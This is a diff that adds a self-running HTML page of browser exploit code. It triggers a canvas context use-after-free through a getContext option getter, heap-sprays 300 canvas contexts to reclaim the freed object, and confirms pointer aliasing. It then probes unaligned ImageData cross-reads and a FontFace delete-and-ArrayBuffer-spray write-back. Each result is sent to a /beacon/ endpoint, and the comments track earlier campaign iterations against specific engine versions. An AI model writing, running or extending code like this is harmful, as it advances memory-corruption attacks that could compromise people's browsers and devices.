@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p858 — the last two Front-A surfaces:
+//   A. ImageData UNALIGNED byte offsets through the UAF pair
+//      (the p817 pixel cross works for aligned writes; a byte ODD-
+//      offset write via putImageData and read at ODD offsets may
+//      behave different through the shared backing)
+//   B. FontFaceSet status write-back across the Canvas pair
+//      (the p640 known shape — 14.22 transferred it at carrier 56;
+//       the P810-campaign FontFace-family died on 14.23 but the
+//       p856/p857 bitmap-snapshot work PUTS the Canvas pair in a
+//       stressed state — does the status byte reflect through the
+//       alias under stress?)
+
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p858-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function main(){
+  bk('BOOT','last two surfaces');
+
+  var c = document.createElement('canvas');
+  c.width = 48; c.height = 1;
+  var stale = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {get: function(){
+    stale = c.getContext('2d'); return true;
+  }});
+  c.getContext('bitmaprenderer', opts);
+  if (!stale){ bk('FAIL','no-stale'); return; }
+  var ctxs = [];
+  for (var i = 0; i < 300; i++){
+    var sc = document.createElement('canvas');
+    sc.width = 48; sc.height = 1;
+    var sx = sc.getContext('2d');
+    sx.lineWidth = 9999.99;
+    ctxs.push({canvas: sc, ctx: sx});
+  }
+  var lw1; try{ lw1 = stale.lineWidth; }catch(e){ lw1 = -1; }
+  if (Math.abs(lw1-9999.99)>=0.01){ bk('FAIL','no-reclaim'); return; }
+  for (var i2 = 0; i2 < ctxs.length; i2++) ctxs[i2].ctx.lineWidth = 1000 + i2;
+  var lw2; try{ lw2 = stale.lineWidth; }catch(e){ lw2 = -1; }
+  var idx = Math.round(lw2) - 1000;
+  if (!(idx >= 0 && idx < ctxs.length)){ bk('FAIL','no-alias'); return; }
+  var alias = ctxs[idx].ctx;
+  bk('S1-OK', 'aliasIdx=' + idx);
+
+  // A: unaligned ImageData writes
+  try{
+    // source canvas with an ODD-size canvas
+    var src = document.createElement('canvas');
+    src.width = 33; src.height = 1;   // odd width
+    var sc = src.getContext('2d');
+    sc.fillStyle = '#102030'; sc.fillRect(0, 0, 33, 1);
+    // putImageData at ODD x within the destination
+    var idOdd = sc.getImageData(17, 0, 8, 1);     // odd-offset source data
+    try{ alias.putImageData(idOdd, 9, 0); }       // odd-offset dest
+    catch(e){ bk('A-ERR','putImageData odd: ' + String(e).slice(0,60)); }
+    // read back at the SAME odd offsets on both sides
+    var pAa = alias.getImageData(9, 0, 4, 1);  // alias odd read
+    var hA = '';
+    for (var qa = 0; qa < 8; qa++) hA += ('0' + pAa.data[qa].toString(16)).slice(-2);
+    var pAs = stale.getImageData(9, 0, 4, 1);  // stale odd read
+    var hS = '';
+    for (var qs = 0; qs < 8; qs++) hS += ('0' + pAs.data[qs].toString(16)).slice(-2);
+    bk('A', 'odd-offset: alias-px=' + hA + ' stale-px=' + hS +
+       ' (match = pure-cross; mismatch = pointer ALIAS inside the pair)');
+  }catch(e){ bk('A-ERR', String(e).slice(0,60)); }
+
+  // B: FontFaceSet status write-back across the Canvas pair
+  try{
+    // load a FontFace, delete it, then use the uaf chain
+    var ff = new FontFace('statusff', 'url(data:font/woff2;base64,AAAA)',
+                          {unicodeRange: 'U+0-7FFF'});
+    var pAdd = document.fonts.add(ff);
+    var pLoad = document.fonts.load("1em statusff", "A");
+    pLoad.then(function(loaded){
+      // delete the face (the p640 trigger shape)
+      try{ document.fonts.delete(ff); }catch(e){}
+      // spray reclaim (the p640 shape: 192B ArrayBuffers)
+      try{
+        var spray = [];
+        for (var s = 0; s < 80; s++) spray.push(new ArrayBuffer(192));
+        // trigger the status write-back — force load again
+        document.fonts.load("1em statusff", "A");
+        // the freed face's status should be written by the engine
+      }catch(e){}
+      // after a tick, check the process state + the (post-trigger) status
+      setTimeout(function(){
+        try{
+          var alive = !!navigator.userAgent;
+          bk('B', 'FontFaceSet status write-back probe; process alive=' + alive +
+             ' (the 14.22 carrier 56 shape; the 14.23 shift may differ)');
+          bk('DONE','last two surfaces complete');
+        }catch(e){ bk('C-ERR', String(e).slice(0,60)); }
+      }, 400);
+    }, function(e){
+      bk('B-FAIL','FontFace load rejected: ' + String(e).slice(0,60));
+      bk('DONE','FontFace path closed');
+    });
+  }catch(e){ bk('B-ERR', String(e).slice(0,60)); }
+}
+main();
+</script>
+</body>
+</html>
